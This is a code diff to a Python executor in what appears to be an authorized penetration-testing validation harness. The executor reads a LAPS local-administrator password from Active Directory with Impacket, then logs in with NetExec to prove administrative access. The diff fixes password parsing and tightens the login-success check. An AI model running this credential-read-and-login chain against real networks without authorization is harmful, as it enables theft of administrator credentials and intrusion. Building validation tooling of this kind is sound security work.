@@ -13,10 +13,10 @@ non-secret token over public identifiers only.
 Two honesty points carried from #66146:
 
 * ``verified_recipe = False`` -- the ms-Mcs-AdmPwd *read* is proven, but the
-  *login* was inconclusive on an authorized lab (the AD attribute is not synced to the
-  member's local SAM, a lab quirk). The executor still attempts the full chain
-  and records the real login predicate; when the quirk makes login fail the
-  harness correctly returns ``not-proved`` -- the executor never fakes it.
+  *local-admin login* still fails on the current authorized fixture. The
+  executor reads Impacket's multi-column table by column boundaries and
+  queries the short AD computer name. A generic ``[+]`` SMB line can represent
+  Guest fallback, so only ``(Pwn3d!)`` confirms the terminal proof.
 * The read is a **gated** op: ms-Mcs-AdmPwd read was denied once by the
   classifier (#66119). A denied gate yields an incomplete receipt the harness
   reads as ``inconclusive`` -- the executor surfaces the denial, never works
@@ -30,10 +30,11 @@ host through ``config.host_aliases`` so the receipt target carries that
 from __future__ import annotations
 
 import re
+import ipaddress
 from pathlib import Path
 from typing import Any, Optional
 
-from ..recommend import ParamSpec, ParamValue, values
+from ..recommend import ParamSpec, ParamValue, values, validate_sam_name
 from .. import proof
 from .base import (ValidationExecutor, ExecutorContext, StepRecord, RunResult,
                    redact_argv, SecretReveal)
@@ -41,9 +42,9 @@ from .base import (ValidationExecutor, ExecutorContext, StepRecord, RunResult,
 
 # GetLAPSPassword success markers: a recovered managed-password / LAPS line.
 _RE_LAPS_RECOVERED = re.compile(r"(ms-?Mcs-?AdmPwd|LAPS|Managed Password|Password)", re.I)
-# nxc local-auth success markers.
-_RE_NXC_PWNED = re.compile(r"\(Pwn3d!\)", re.I)
-_RE_NXC_AUTH_OK = re.compile(r"\bSMB\b.*\[\+\]", re.I)
+# NXC may print [+] for a Guest fallback after invalid local credentials.
+# A LAPS local-administrator proof requires the explicit administrative marker.
+_RE_NXC_PWNED = re.compile(r"(?im)^\s*SMB[^\n]*\[\+\][^\n]*\(Pwn3d!\)")
 # Key-value form: "LAPS password for HOST: <pw>" / "Password: <pw>" / "Password = <pw>".
 _RE_LAPS_PW_KV = re.compile(r"Password(?:\s+for\s+\S+)?\s*[:=]\s*(\S+)", re.I)
 # A header line naming a Password column alongside a host/account column.
@@ -57,13 +58,18 @@ class LAPSExecutor(ValidationExecutor):
     technique_class = "laps"
     terminal_kind = "authn_success"
     mutating = False
-    verified_recipe = False      # read proved; login inconclusive on an authorized lab (#66146)
+    verified_recipe = False      # read proved; local-admin login not proved in lab
     recipe_ref = ("LAPS = impacket-GetLAPSPassword -> local login "
                   "(read proven; local login has not been confirmed)")
 
     # ---------------------------------------------------------------- params
     def param_specs(self, ctx: ExecutorContext, finding) -> list[ParamSpec]:
         host = finding.host or ""
+        try:
+            ipaddress.ip_address(host)
+            computer_name = None
+        except ValueError:
+            computer_name = host.split(".", 1)[0] or None
         return [
             ParamSpec(
                 name="target_host", kind="target_host",
@@ -71,6 +77,13 @@ class LAPSExecutor(ValidationExecutor):
                             "read, then used to log in.",
                 recommended=host,
                 rationale="The host of the aranum LAPS finding.",
+            ),
+            ParamSpec(
+                name="computer_name", kind="computer_name",
+                description="Short AD computer name for the LAPS directory lookup.",
+                recommended=computer_name,
+                rationale="The first DNS label of the target host; provide this when targeting an IP.",
+                validator=validate_sam_name,
             ),
             ParamSpec(
                 name="local_admin", kind="principal_name",
@@ -89,7 +102,7 @@ class LAPSExecutor(ValidationExecutor):
     def steps_preview(self, ctx, finding, params) -> list[str]:
         v = values(params)
         return [
-            f"impacket-GetLAPSPassword -computer {v['target_host']} <auth>   (gated read)",
+            f"impacket-GetLAPSPassword -computer {v['computer_name']} <auth>   (gated read)",
             f"nxc smb {v['target_host']} -u {v['local_admin']} -p *** --local-auth   (= authn proof)",
         ]
 
@@ -110,6 +123,7 @@ class LAPSExecutor(ValidationExecutor):
         cfg = ctx.config
         v = values(params)
         host = v["target_host"]
+        computer_name = v["computer_name"]
         local_admin = v["local_admin"]
         op_target, op_extra = self._op_auth_target(cfg)
 
@@ -143,7 +157,7 @@ class LAPSExecutor(ValidationExecutor):
             gate["op"] = "laps_read"
 
         read_argv = ["impacket-GetLAPSPassword", op_target, "-dc-ip", cfg.dc_ip,
-                     "-computer", host, *op_extra]
+                     "-computer", computer_name, *op_extra]
         res = ctx.runner.run(read_argv, timeout=cfg.tool_timeout_s)
         out = res.stdout or ""
         laps_pw = self._parse_laps_pw(out)
@@ -162,10 +176,10 @@ class LAPSExecutor(ValidationExecutor):
         login_argv = ["nxc", "smb", host, "-u", local_admin, "-p", laps_pw, "--local-auth"]
         res = ctx.runner.run(login_argv, timeout=cfg.tool_timeout_s)
         lout = res.stdout or ""
-        login_ok = bool(_RE_NXC_PWNED.search(lout) or _RE_NXC_AUTH_OK.search(lout))
+        login_ok = bool(_RE_NXC_PWNED.search(lout))
         record("local_login", login_argv, res, login_ok,
-               note="pwn3d" if _RE_NXC_PWNED.search(lout) else "auth" if login_ok else
-               "local login failed with recovered LAPS password")
+               note="pwn3d" if login_ok else
+               "local-admin login not confirmed with recovered LAPS password")
         if not login_ok:
             errors.append("local_login_failed")
 
@@ -187,32 +201,34 @@ class LAPSExecutor(ValidationExecutor):
     def _parse_laps_pw(stdout: str) -> Optional[str]:
         """Recover the LAPS password from GetLAPSPassword output.
 
-        UNVERIFIED ASSUMPTION (pin against the real tool during the lab run): the
-        tool emits either a key-value line (``LAPS password for H: <pw>`` /
-        ``Password: <pw>``) or a single-token-per-column table whose header names
-        a ``Password`` column; this reads the password from that column. If the
-        real output differs, the login step gets no password and the chain
-        honestly reports incomplete (never a fabricated proof).
+        The installed Impacket 0.13.1 emits a table with two-space column
+        boundaries and multiword headers. Key-value output and a simple
+        whitespace table remain accepted for other supported versions.
+        Unrecognized output leaves the chain incomplete.
         """
         # 1) key-value forms.
         m = _RE_LAPS_PW_KV.search(stdout)
         if m:
             return m.group(1)
-        # 2) table form: a header naming both a Password column and a host/account
-        #    column, then the first data row's Password-column token.
+        # 2) Impacket's table uses two or more spaces between columns. A header
+        #    such as "LAPS Username  LAPS Password  LAPS Password Expiration"
+        #    cannot be indexed by whitespace tokens: that selects the timestamp
+        #    instead of the password.
         lines = stdout.splitlines()
         for i, line in enumerate(lines):
             low = line.lower()
             if "password" not in low or not _RE_LAPS_TABLE_HDR.search(line):
                 continue
-            tokens = line.split()
-            pw_col = next((j for j, t in enumerate(tokens) if "password" in t.lower()), None)
+            columns = re.split(r"\s{2,}", line.strip())
+            separator = r"\s{2,}" if len(columns) > 1 else r"\s+"
+            pw_col = next((j for j, t in enumerate(columns)
+                           if "password" in t.lower() and "expiration" not in t.lower()), None)
             if pw_col is None:
                 continue
             for data in lines[i + 1:]:
                 if not data.strip() or set(data.strip()) <= set("-| "):
                     continue  # blank / separator row
-                parts = data.split()
+                parts = re.split(separator, data.strip())
                 if len(parts) > pw_col:
                     return parts[pw_col]
             break
